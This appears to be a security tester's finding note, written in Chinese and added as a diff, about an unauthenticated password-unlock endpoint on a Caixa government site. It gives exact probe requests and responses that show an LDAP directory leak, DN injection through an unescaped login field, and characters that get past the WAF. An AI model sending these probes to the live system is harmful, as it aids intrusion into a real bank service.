@@ -1,0 +1,45 @@
+## 端点
+POST https://cadastrodeusuario.caixa.gov.br/sicdu-convenios-web/rest/seguranca/desbloqueiasenha/
+Header: SIGLA_SISTEMA: SICDU / Content-Type: application/json
+Body: {"login":"<uid/email>","senhaAtual":"<激活码>","senha":"<新口令>","confSenha":"<重复>","cpf":"<cpf>","dataNascimento":"<dd/MM/yyyy>"}
+
+## 步骤与回显（实测）
+
+### step1 同族 esquecisenha（证明 rest/seguranca 命名空间对未认证开放、且无存在性差分）
+POST /sicdu-convenios-web/rest/seguranca/esquecisenha
+{"login":"artex9f2@example.com","confirmarLogin":"artex9f2@example.com","cpf":"00000000191","dataNascimento":"01/01/1900"}
+→ HTTP 200
+{"resultado":null,"mensagem":"Uma nova senha foi gerada. Será encaminhado um e-mail ... para a caixa postal do usuário artex9f2@example.com ...","codigoRetorno":"0","msgID":"MN053"}
+（任意输入都成功，无差分，不回传口令 —— 不能当用户枚举 oracle）
+
+### step2 未认证让服务端执行 LDAP 查找，并原样回显内部目录结构 + 原始 Java 异常
+POST /sicdu-convenios-web/rest/seguranca/desbloqueiasenha/
+{"login":"artex9f2@example.com","senhaAtual":"000000","senha":"7xK9pQ2z","confSenha":"7xK9pQ2z","cpf":"00000000191","dataNascimento":"01/01/1900"}
+→ HTTP 200
+{"resultado":null,
+ "mensagem":"javax.naming.NameNotFoundException: [LDAP: error code 32 - No Such Object]; remaining name 'uid=artex9f2@example.com,ou=people,o=caixa_inter'",
+ "codigoRetorno":"-1","sistema":null,
+ "msgID":"javax.naming.NameNotFoundException: ..."}
+要点：错误码 32（No Such Object）说明确实做了目录查找，不是本地参数校验；内部 DN 与目录树 ou=people,o=caixa_inter、uid 的邮箱格式一并泄露；且激活码/CPF/出生日期在 uid 查找前未被校验。
+
+### step3 DN 注入面：login 未做 DN 转义即拼接
+{"login":"x,ou=people,o=caixa_inter","senhaAtual":"000000","senha":"7xK9pQ2z","confSenha":"7xK9pQ2z","cpf":"00000000191","dataNascimento":"01/01/1900"}
+→ HTTP 200
+{"mensagem":"javax.naming.NameNotFoundException: [LDAP: error code 32 - No Such Object]; remaining name 'uid=x,ou=people,o=caixa_inter,ou=people,o=caixa_inter'","codigoRetorno":"-1","msgID":"..."}
+→ 逗号被当作 RDN 分隔符透传，未转义/未过滤（DN 注入面成立；能否用于越权或伪造身份未在真实账号上验证）。
+
+## 参数校验顺序（实测）
+- confSenha ≠ senha → 118B MA024「Digite novamente sua nova senha.」
+- senha / senhaAtual 为空 → MA066 必填
+- 口令不符合规范 → 174B MNERRO031（12345678 / Abc12345 / Caixa@2026 被拒；8 位混合 7xK9pQ2z 通过）
+- 通过后才进入 uid=<login>,ou=people,o=caixa_inter 的 LDAP 查找
+
+## 同族阴性
+- esquecisenha：任意输入统一 MN053 成功，无差分、不回传口令。
+- validalinkdesbloqueio：1234/8/12/16/32 位数字、UUID、base64、随机字母共 8 形态全部 HTTP 200/103B「Link Inválido.」MNERRO034。
+
+## WAF
+login 含反斜杠或圆括号 → Azion 边缘 HTTP 400 + 约 10365B「Azion - Default error page」；逗号、星号可通过。
+
+## 未验证 / 不要当结论
+已知 uid 后是否能在不校验激活码的情况下覆盖真实口令：未闭环验证（授权约束，不触碰真实客户账号）。因此本条目只确认「未认证信息泄露 + DN 拼接未转义」。
